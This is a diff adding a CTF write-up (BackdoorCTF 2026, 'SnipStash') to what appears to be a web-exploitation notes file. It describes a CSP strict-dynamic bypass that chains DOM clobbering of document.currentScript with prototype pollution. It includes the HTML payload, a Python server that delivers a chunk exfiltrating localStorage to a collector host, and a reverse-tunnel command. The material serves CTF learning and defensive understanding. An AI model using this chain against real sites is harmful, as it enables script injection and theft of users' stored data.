@@ -23,6 +23,7 @@ Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles,
 - [CSP Bypass via Attacker-Controlled Mime Type for Same-Origin Scripts (Midnight Sun CTF Finals 2018)](#csp-bypass-via-attacker-controlled-mime-type-for-same-origin-scripts-midnight-sun-ctf-finals-2018)
 - [React Component State Extraction via __reactInternalInstance$ (RCTF 2018)](#react-component-state-extraction-via-__reactinternalinstance-rctf-2018)
 - [CloudFlare Cache Poisoning via .js Username + Stored Self-XSS (CONFidence 2019 Teaser)](#cloudflare-cache-poisoning-via-js-username--stored-self-xss-confidence-2019-teaser)
+- [CSP strict-dynamic Bypass via DOM Clobbering and Webpack publicPath Hijack (BackdoorCTF 2026)](#csp-strict-dynamic-bypass-via-dom-clobbering-and-webpack-publicpath-hijack-backdoorctf-2026)
 
 ---
 
@@ -782,3 +783,56 @@ s.get(f'http://target/profile/{user}')
 **Key insight:** CDNs cache by URL path/extension, not response `Content-Type` or `Vary: Cookie`; a `.js` (or `.css`, `.svg`, `.ico`, `.png`) suffix often flips a per-user page into a globally-shared static asset and converts a self-XSS into a wormable stored XSS. Always test whether appending common static extensions yields the *same* authenticated content from an unauthenticated fetch — that is the poisoning primitive. Admin-bot challenges behind CloudFlare are especially vulnerable; once poisoned, the next admin visit executes your payload with their cookies.
 
 **References:** CONFidence CTF 2019 Teaser — Web 50, writeup 13925. Background: [PortSwigger: Practical Web Cache Poisoning](https://portswigger.net/blog/practical-web-cache-poisoning).
+
+---
+
+## CSP strict-dynamic Bypass via DOM Clobbering and Webpack publicPath Hijack (BackdoorCTF 2026)
+
+**Pattern (SnipStash):** A note preview renders attacker HTML before two nonced scripts under `script-src 'nonce-...' 'strict-dynamic'`, so inline/event handlers and literal `<script>` injection are dead. The app's Webpack 5 bundle also has a prototype-pollution path setter and dynamically loads a chunk via `__webpack_require__.p` (publicPath) derived from `document.currentScript.src`. Two allowed tags — an `<input name="__proto__[widgets][enabled]" value="1">` and an `<img name="currentScript" src="https://<collector>/x/y">` — pollute `Object.prototype.widgets.enabled` and clobber `document.currentScript`, making the bundle fetch `widget.chunk.js` from the attacker server. The server-side CSP `strict-dynamic` trusts that script because it was loaded by the already-trusted bundle.
+
+- **Sanitizer surface:** note HTML kept `id`, `name`, `<input>`, `<form>`, `<img>`; `on*=` renamed to `data-x`; literal `javascript:` blocked; `<script>` escaped. DOMPurify 3.2.3 was bundled but unused.
+- **CSP:** `default-src 'none'; script-src 'nonce-...' 'strict-dynamic'; style-src 'unsafe-inline'; img-src *; connect-src 'self'; base-uri 'none'`. `strict-dynamic` ignores host allowlists for scripts but propagates trust to scripts created by trusted scripts; `img-src *` still permits exfiltration via `new Image()`.
+- **Deobfuscation:** `/assets/app.bundle.js` is a 654 KB Webpack 5 bundle obfuscated by obfuscator.io (RC4 string array). Run `npx webcrack app.bundle.js -o out` (webcrack 2.16.0) to recover readable modules; grep for `widgets`, `currentScript`, and `publicPath`.
+- **Gadget 1 — prototype pollution:** path setter `_0x5e3fc0` walks bracket segments into a plain object and accepts `__proto__`, so `__proto__[widgets][enabled]` makes `{}.widgets.enabled` truthy. The widget loader checks `{}.widgets.enabled`, calls `$.ajax("/widgets.json")`, then `__webpack_require__.e(303)`.
+- **Gadget 2 — `document.currentScript` clobbering:** `<img name="currentScript" src="...">` creates a named property on `document` that shadows the built-in `currentScript`. The bundle computes its public path `p` from `document.currentScript.src`, normally `/assets/`; the clobbered value points it at the attacker's directory.
+- **Exfil:** `widget.chunk.js` reads `localStorage` (where the admin flag lives) and sends it with `new Image().src = "<collector>/c?k=ls&d=" + encodeURIComponent(JSON.stringify(localStorage))`. `connect-src 'self'` blocks fetch/XHR, but `img-src *` allows images.
+- **Payload:**
+  ```html
+  <input name="__proto__[widgets][enabled]" value="1">
+  <img name="currentScript" src="https://<collector>/x/y">
+  ```
+- **Hosting gotcha:** `webhook.site` returns 404 for `.js` paths (even after enabling a default 200 response), so serve the chunk locally with Python `http.server` (`Content-Type: text/javascript`) behind a tunnel such as `ssh -R 80:127.0.0.1:8766 serveo.net`. Check `hits.log` for `GET /c?k=ls...`.
+- **Alternate public route (jpalgo):** jQuery 3.5.1 `ajaxExtend` prototype pollution plus a `data:` / `scriptAttrs` ajax gadget, avoiding the Webpack publicPath trick.
+
+```python
+import http.server, urllib.parse
+
+CHUNK = """
+try {
+  const d = JSON.stringify(localStorage);
+  new Image().src = "https://__HOST__/c?k=ls&d=" + encodeURIComponent(d);
+} catch (e) {}
+"""
+
+class Handler(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        u = urllib.parse.urlparse(self.path)
+        if u.path.endswith("widget.chunk.js"):
+            host = self.headers["Host"].encode()
+            body = CHUNK.replace("__HOST__", host.decode()).encode()
+            self.send_response(200)
+            self.send_header("Content-Type", "text/javascript")
+            self.end_headers()
+            self.wfile.write(body)
+        else:
+            with open("hits.log", "a") as f:
+                f.write(self.path + "\n")
+            self.send_response(200)
+            self.end_headers()
+
+http.server.HTTPServer(("127.0.0.1", 8766), Handler).serve_forever()
+```
+
+**Key insight:** DOM clobbering works against JS globals, not only HTML forms: `<img name="currentScript">` shadows `document.currentScript`, and any path setter that accepts `__proto__` turns an innocuous `<input name="__proto__[a][b]">` into prototype pollution. Chain both to make a defensively configured `strict-dynamic` bundle load your script: the CSP is satisfied because the *trusted* bundle initiates the script request. Serve JavaScript with the right MIME type and verify the exact chunk filename/URL prefix from the bundle.
+
+**References:** BackdoorCTF 2026 — SnipStash (author 3x0tic; target `136.71.2.216:6017`); jpalgo public alternate route.
